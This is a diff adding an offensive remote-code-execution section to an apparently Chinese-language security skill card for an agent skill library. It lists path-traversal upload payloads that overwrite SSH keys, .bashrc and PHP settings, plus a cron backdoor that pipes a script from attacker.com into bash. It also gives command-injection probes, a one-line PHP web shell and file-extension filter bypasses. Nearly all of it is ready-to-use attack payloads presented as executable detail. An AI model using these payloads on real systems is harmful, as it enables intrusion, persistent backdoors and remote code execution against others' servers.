@@ -189,6 +189,65 @@ bashfuscator -c "cat /etc/passwd" -t 1        # -t 混淆级别, -s 编码层数
 
 > 原脚本与字典仍在 hermes-skills/security/command-injection-testing/references/ 下，未移动。
 
+### 补充：offensive-rce 的可执行细节
+
+> 源卡 `hermes-skills/security/offensive-rce/SKILL.md`（26895 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**Chaining and Escalation**
+
+```bash
+# Overwrite SSH authorized_keys
+PUT /upload?path=../../.ssh/authorized_keys
+
+# Overwrite cron job
+PUT /upload?path=../../etc/cron.d/backdoor
+Content: * * * * * root curl http://attacker.com/shell.sh | bash
+
+# Overwrite bash profile
+PUT /upload?path=../../.bashrc
+
+# Overwrite PHP auto-prepend
+PUT /upload?path=../../.user.ini
+Content: auto_prepend_file=/tmp/shell.php
+```
+
+**Hunt**
+
+```bash
+# Basic injection
+; whoami
+| whoami
+|| whoami
+& whoami
+&& whoami
+`whoami`
+$(whoami)
+
+# Time-based detection
+; sleep 10
+| sleep 10 &
+|| ping -c 10 127.0.0.1
+```
+
+**Vulnerabilities**
+
+```php
+# Minimal shell
+<?php system($_GET['c']); ?>
+
+# Bypass extension filters
+shell.php.jpg
+shell.php%00.jpg     # Null byte (PHP <5.3)
+shell.php%0a.jpg     # Newline
+shell.php.....       # Multiple dots
+shell.pHp            # Case variation
+shell.php%20         # Trailing space
+shell.php::$DATA     # Windows NTFS ADS
+shell.php/           # Trailing slash (IIS)
+
+# Content-Type manipulation
+```
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给谁 |
